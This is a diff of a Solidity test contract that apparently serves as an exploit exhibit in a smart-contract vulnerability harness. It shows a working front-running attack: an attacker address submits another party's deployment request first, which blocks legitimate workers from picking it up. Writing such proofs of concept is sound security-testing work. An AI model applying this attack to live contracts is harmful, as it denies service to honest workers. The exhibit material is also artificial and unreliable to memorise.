@@ -1,66 +1,64 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
-
 import "./ExhibitHarness.sol";
 
-contract Exploit_446_L00_r1 is ExhibitHarness {
-    address internal constant VICTIM = address(0xBEEF);
-    address internal constant WORKER = address(0x4d6585D89F889F29f77fd7Dd71864269BA1B31df);
-    address internal constant ATTACKER = address(0xCAFE);
-
-    function _setupPayment() private {
-        blueprint.addPaymentAddress(address(mockToken));
-        blueprint.setCreateAgentTokenCost(address(mockToken), 0);
-        blueprint.setUpdateCreateAgentTokenCost(address(mockToken), 0);
-    }
-
-    function _createIssuedRequest(bytes32 pid) private returns (bytes32 requestID) {
-        vm.prank(VICTIM);
-        requestID = blueprint.createAgentWithToken(
-            pid,
-            "test base64 proposal",
-            address(0),
-            "app.crestal.network",
-            address(mockToken)
-        );
-    }
-
-    function _submitData(bytes32 pid, bytes32 requestID) private pure returns (bytes memory) {
-        return abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pid, requestID);
-    }
-
+contract Exploit_446_L03_r1 is ExhibitHarness {
     function exploit() internal override {
         _impact("token_decimals", 18);
         _impact("cond_front_run", 1);
 
-        _setupPayment();
+        address signer = vm.addr(0xA11CE);
+        address attacker = address(0xA77AC);
+        address worker1 = address(0xB0B1);
+        address worker2 = address(0xB0B2);
+        _attacker(attacker);
 
-        bytes32 pid1 = bytes32(uint256(1));
-        bytes32 pid2 = bytes32(uint256(2));
-        bytes32 req1 = _createIssuedRequest(pid1);
-        bytes32 req2 = _createIssuedRequest(pid2);
+        blueprint.addPaymentAddress(address(mockToken));
+        blueprint.setCreateAgentTokenCost(address(mockToken), 100e18);
 
-        // Legitimate worker accepts the first issued request.
-        vm.prank(WORKER);
+        mockToken.mint(signer, 1000e18);
+        vm.prank(signer);
+        mockToken.approve(address(blueprint), type(uint256).max);
+
+        bytes32 projectA = keccak256("projectA");
+        bytes32 reqA = _createSignedRequest(signer, projectA, "proposalA", "serverA");
+
+        vm.startPrank(worker1);
         bool okBefore = _probe(
-            "workerSubmitDeploymentRequest",
+            "workerPickup",
             address(blueprint),
-            _submitData(pid1, req1)
+            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", projectA, reqA)
         );
-        assertTrue(okBefore, "legitimate worker could not accept first request");
+        vm.stopPrank();
+        assertTrue(okBefore, "before probe failed");
 
-        // Attacker front-runs the legitimate worker on the second request.
-        _attacker(ATTACKER);
-        vm.prank(ATTACKER);
-        blueprint.submitDeploymentRequest(pid2, req2);
+        bytes32 projectB = keccak256("projectB");
+        bytes32 reqB = _createSignedRequest(signer, projectB, "proposalB", "serverB");
 
-        // A fresh legitimate worker submission for request #2 must now fail.
-        vm.prank(WORKER);
+        vm.prank(attacker);
+        blueprint.submitDeploymentRequest(projectB, reqB);
+
+        vm.startPrank(worker2);
         bool okAfter = _probe(
-            "workerSubmitDeploymentRequest",
+            "workerPickup",
             address(blueprint),
-            _submitData(pid2, req2)
+            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", projectB, reqB)
         );
-        assertFalse(okAfter, "attacker did not block legitimate worker");
+        vm.stopPrank();
+        assertFalse(okAfter, "after probe should fail");
+    }
+
+    function _createSignedRequest(
+        address signer,
+        bytes32 projectId,
+        string memory proposal,
+        string memory serverURL
+    ) private returns (bytes32 requestID) {
+        bytes32 digest = blueprint.getRequestDeploymentDigest(projectId, proposal, serverURL);
+        (uint8 v, bytes32 r, bytes32 s) = vm.sign(0xA11CE, digest);
+        bytes memory sig = abi.encodePacked(r, s, v);
+        requestID = blueprint.createAgentWithTokenWithSig(
+            projectId, proposal, address(0), serverURL, address(mockToken), sig
+        );
     }
 }
